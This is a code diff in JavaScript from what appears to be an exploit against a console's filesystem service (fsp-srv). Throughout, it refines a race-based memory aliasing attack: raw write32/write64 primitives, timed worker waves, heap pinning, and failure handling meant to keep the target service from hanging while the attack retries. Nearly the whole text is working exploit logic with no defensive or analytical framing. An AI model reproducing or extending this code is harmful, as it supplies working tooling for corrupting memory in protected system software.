                     write32(pinPkt + 0x18n, BigInt(createPinThisWave ? 200 : 1009));
 
-                    /*
-                     * The candidate-read slot is added to this wave only, and its handle is
-                     * patched into the frame here: the candidate is opened after the plans are
-                     * built, so the handle cannot be baked in at setup. The trigger uses the
-                     * same late-patch mechanism.
-                     */
-                    const launchCandidateRead = candidateReadPendingState;
-                    const waveRoles = helpers.rolesForWave(config, launchCandidateRead);
-                    const expectedWorkers = waveRoles.length;
+                    const expectedWorkers = config.WORKER_COUNT;
+                    const vmRun = runVmCopyWave(vmWave, {
+                        group,
+                        triggerHandle,
+                        expectedWorkers
+                    });
 
-                    if (launchCandidateRead) {
-                        const readIdx = config.CANDIDATE_READ_ROLE;
-                        write64(frameArgSlot(waveData.frames[readIdx].frame,
-                                             waveData.frames[readIdx].count,
-                                             sendIndices[readIdx], 0),
-                                BigInt(candidateHandle));
+                    if (!vmRun.ok) {
+                        workerStateSafe = false;
+
+                        /*
+                         * A timed-out wave can still have workers inside their plan. Stop and
+                         * join them before closing the group: an unanswered worker may still
+                         * send on that session, and a close request racing it can wedge
+                         * fsp-srv. When the join fails the group stays untouched for the
+                         * reboot, and the unsafe state skips the rest of the cleanup IPC.
+                         */
+                        const waveStopped = stopVmCopyWaveExecutor(vmWave);
+
+                        if (waveStopped.ok === true) {
+                            closeReservationGroup(group, true, pktBuf);
+                        }
+
+                        seriesMember = null;
+                        seriesOuterOpen = false;
+                        stepHardFailure = "vm-copy-wave-timeout";
+                        noteCopyFailure(stepHardFailure);
+                        allStepsOk = false;
+
+                        if (isVerboseLogging()) {
+                            await verboseLog("VM copy wave failed: " +
+                                (vmRun.error || "unknown"));
+                        }
+
+                        break;
                     }
 
-                    const wave = executeWave(waveData.frames, rawScheduling,
-                                             workerResources, gates, sendIndices,
-                                             waveRoles);
+                    const wave = vmRun.wave;
 
                     if (wave.started === expectedWorkers) {
                         wavesStarted++;
@@ -840,9 +1042,12 @@ export async function installCacheAlias({
                         wave.started < expectedWorkers) {
 
                         const relCode = roleSendCode(waveData.frames, 9, sendIndices[9]);
+
                         closeReservationGroup(group,
                                               wave.created < expectedWorkers ||
                                 relCode !== 0, pktBuf);
+                        seriesMember = null;
+                        seriesOuterOpen = false;
 
                         if (wave.created === expectedWorkers &&
                             wave.pinned < expectedWorkers) {
@@ -858,6 +1063,9 @@ export async function installCacheAlias({
 
                     if (wave.joined < expectedWorkers) {
                         workerStateSafe = false;
+                        closeReservationGroup(group, true, pktBuf);
+                        seriesMember = null;
+                        seriesOuterOpen = false;
                         stepHardFailure = "worker-join-failed";
                         noteCopyFailure(stepHardFailure);
                         allStepsOk = false; break;
@@ -865,42 +1073,9 @@ export async function installCacheAlias({
 
                     wavesJoined++;
 
-                    /*
-                     * The read is observed after the wave, never before it: the copy step has
-                     * already been sent, so a failure here ends the step and lets cleanup retire
-                     * the entry instead of pretending the write did not happen.
-                     */
-                    if (launchCandidateRead) {
-                        candidateReadPendingState = false;
-                        candidatePrimeHex = helpers.readHexBytes(candidateReadBuf,
-                                                                 config.CANDIDATE_READ_BYTES);
-
-                        /*
-                         * Offset 0 on the candidate has to return what offset 0 returns on the
-                         * original storage. Comparing it to the alias offset instead would always
-                         * fail, because S13 refuses a candidate whose two control reads match.
-                         */
-                        if (!candidatePrimeHex) {
-                            stepHardFailure = "candidate-read-failed";
-                        } else if (candidatePrimeHex !== controlHex) {
-                            stepHardFailure = "candidate-read-mismatch";
-                        }
-
-                        if (stepHardFailure) {
-                            noteCopyFailure(stepHardFailure);
-                            closeReservationGroup(group,
-                                                  roleSendCode(waveData.frames, 9,
-                                                               sendIndices[9]) !== 0, pktBuf);
-                            allStepsOk = false;
-                            break;
-                        }
-                    }
-
-                    const wResult = helpers.analyzeWave("cache-" + stepIdx,
-                                                        wave, waveData, group, createPinThisWave,
+                    const wResult = helpers.analyzeWave(wave, waveData, group, createPinThisWave,
                                                         {...analysis, pinHandle, pinFirstWaveQualified,
                                                             renamePathBuffers, renameInputBefore,
-                                                            expectedWorkers,
                                                             sendIndices: sendIndices});
                     pinHandle = wResult.pinHandle;
                     pinFirstWaveQualified = wResult.pinFirstWaveQualified;
@@ -908,9 +1083,11 @@ export async function installCacheAlias({
                     const releaseWasSent = roleSendCode(waveData.frames, 9, sendIndices[9]) === 0;
 
                     closeReservationGroup(group, !releaseWasSent, pktBuf);
+                    seriesMember = null;
+                    seriesOuterOpen = false;
 
                     copyWavesTotal++;
-                    recordDoseDelivery(wResult.dose, doseCounters);
+                    stepWaves++;
                     stepLastState = wResult.counterVector?.after || stepLastState;
                     copyEndState = wResult.counterVector?.after || copyEndState;
                     trackRange(stepMarginRange, wResult.marginUsRaw);
@@ -931,7 +1108,7 @@ export async function installCacheAlias({
                     /*
                      * A pin that answered but missed its window or its allocation
                      * cost cannot anchor the heap for the next wave. Close it and
-                     * let the next copy wave create a fresh one; replaying waves on
+                     * let the next copy wave create a fresh one; retrying waves on
                      * an unqualified handle would fail pin-1st forever.
                      */
                     if (createPinThisWave && !pinFirstWaveQualified && pinHandle) {
@@ -1062,18 +1239,21 @@ export async function installCacheAlias({
 
                     copyFailureReason = stepFailureReason;
                     copyStepFailures.push({step: stepIdx + 1,
-                        attempts: stepAttempts, windowRejects: stepWindowFail,
+                        attempts: stepAttempts, groupAttempts: stepGroupAttempts,
+                        windowRejects: stepWindowFail,
                         preReleaseRejects: stepPreLow, pathMismatches: stepPathMiss,
                         reason: stepFailureReason});
 
                     if (isVerboseLogging()) {
                         await verboseLog("Memory alias step " +
-                            (stepIdx + 1) + "/" + steps.length + " rejected after " + stepAttempts + " waves: window=" +
+                            (stepIdx + 1) + "/" + steps.length + " rejected after " + stepWaves + " waves: window=" +
                             stepWindowFail + ", cache=" + stepPreLow + ", changed-path=" + stepPathMiss +
                             formatCopyWaveDiagnostics(stepGateFailures,
                                                       stepShapeMissing, stepMarginRange, stepCacheRange,
                                                       stepPathReplyFailures,
-                                                      stepSendFailures) + formatStepState(stepLastState) + ".");
+                                                      stepSendFailures) +
+                            (stepGroupAttempts > stepAttempts ? " · group-attempts=" + stepGroupAttempts : "") +
+                            formatStepState(stepLastState) + ".");
                     }
 
                     allStepsOk = false; break;
@@ -1085,6 +1265,7 @@ export async function installCacheAlias({
                     await verboseLog("Memory alias step " +
                         (stepIdx + 1) + "/" + steps.length + " accepted after " +
                         stepAttempts + " waves" + formatAcceptedCopyWaveDetails(acceptedResult) +
+                        (stepGroupAttempts > stepAttempts ? " · group-attempts=" + stepGroupAttempts : "") +
                         formatCopyStepRejections(stepAttempts, stepGateFailures,
                                                  stepShapeMissing, stepPathReplyFailures) + ".");
                 }
@@ -1103,6 +1284,7 @@ export async function installCacheAlias({
             aliasInstalled = allStepsOk && !stoppedByUser;
         }
 
+        closeSeriesFactory();
     }
 
     /*
@@ -1140,12 +1322,11 @@ export async function installCacheAlias({
     return {ok: true, aliasInstalled, candidateCacheNeedsRetirement,
         copyStepsCompleted, copyStepsExpected, copyWavesTotal, canaryFlipWaves,
         canaryTypeFlipWaves, canaryReadFailWaves,
-        doseWaves: doseCounters.waves, doseFullWaves: doseCounters.full,
         copyEndState, copyFailureReason, heldBursts,
         classPageBurstTarget: burstTarget, classPageBurstsHeld,
         copyFailureCounts, copyStepFailures, wavesJoined, wavesStarted, copyGroupDelta,
         workerStateSafe, stoppedByUser, pinHandle, pinFirstWaveQualified,
-        primeHex: candidatePrimeHex};
+        primeHex: primeHex};
 }
 
 /** Tally the gates and the overlap roles a rejected wave missed. */
@@ -1239,27 +1420,6 @@ function recordSendFailures(sendFailures, sendCodes, config) {
         const key = (config.roleLabels[role] || String(role)) + "/0x" + raw.toString(16);
 
         sendFailures[key] = (sendFailures[key] || 0) + 1;
-    }
-}
-
-/**
- * Count what the guards actually held on one copy wave.
- *
- * A wave whose guards did not all stay in flight places its buffer farther from the array, so its
- * short proves nothing about the run. The attempt only earns a proof from a wave that carried the
- * full dose, which is why the two counts travel instead of a boolean.
- */
-function recordDoseDelivery(dose, counters) {
-    const guardCount = Number(dose?.guardCount);
-
-    if (!Number.isSafeInteger(guardCount) || guardCount <= 0) {
-        return;
-    }
-
-    counters.waves++;
-
-    if (Number(dose.liveCount) >= guardCount) {
-        counters.full++;
     }
 }
 
